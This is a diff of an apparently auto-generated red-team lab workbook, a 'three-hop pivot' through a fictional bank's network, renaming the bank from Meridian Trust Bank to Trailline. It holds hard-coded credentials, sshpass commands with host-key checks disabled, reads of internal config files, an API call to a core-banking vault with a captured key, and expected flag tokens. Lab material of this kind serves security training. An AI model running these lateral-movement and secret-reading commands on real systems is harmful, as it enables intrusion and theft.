@@ -1,4 +1,4 @@
-# Meridian Trust Bank - Three-Hop Pivot
+# Trailline - Three-Hop Pivot
 
 !!! note "Workbook generated from the lab definition"
     This walkthrough was generated from `linux-4-3-three-hop-pivot/lab.yaml` and reviewed for
@@ -8,7 +8,7 @@
 
 ## Before You Begin
 
-- [ ] Launched **Meridian Trust Bank - Three-Hop Pivot** in the platform
+- [ ] Launched **Trailline - Three-Hop Pivot** in the platform
 - [ ] Opened the lab browser or terminal
 - [ ] You can reach the target shown in the exercise
 - [ ] Estimated time: **55 minutes** · Difficulty: **intermediate**
@@ -21,7 +21,7 @@
 
 ## Scenario
 
-Meridian Trust Bank, a mid-size commercial bank headquartered in Denver, has
+Trailline, a mid-size commercial bank headquartered in Denver, has
 engaged your red team for an internal network penetration test. Phase 1 is
 complete - your team obtained SSH credentials for a teller workstation through
 a social engineering engagement:
@@ -30,7 +30,7 @@ a social engineering engagement:
   Password: M3r1d14n_T3ll3r#
 
 Your team lead, Sarah Chen, briefs you: "We have a foothold on one of their
-teller machines. Meridian's CISO insists their internal segmentation prevents
+teller machines. Trailline's CISO insists their internal segmentation prevents
 lateral movement - the teller systems can't reach anything sensitive. I need
 you to prove otherwise. Work your way from the teller box to their app server,
 then from there to the core banking API. Each hop should get you closer to
@@ -108,7 +108,7 @@ Expected: `appuser`
 **Read API config from host-b and get token 2**
 
 ```bash
-sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@<target> 'cat /opt/meridian/services/api-gateway/config.yml 2>/dev/null && echo --- && cat /home/appuser/marker.txt' 2>&1
+sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@<target> 'cat /opt/trailline/services/api-gateway/config.yml 2>/dev/null && echo --- && cat /home/appuser/marker.txt' 2>&1
 ```
 
 Expected: `h0p`
@@ -116,7 +116,7 @@ Expected: `h0p`
 **Curl host-c API with discovered API key to get token 3**
 
 ```bash
-sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@<target> 'curl -s -H "X-API-Key: MTB_k3y_h0p_l4t3r4l" http://meridian-core:8080/api/vault' 2>&1
+sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@<target> 'curl -s -H "X-API-Key: MTB_k3y_h0p_l4t3r4l" http://trailline-core:8080/api/vault' 2>&1
 ```
 
 Expected: `l4t3r4l`
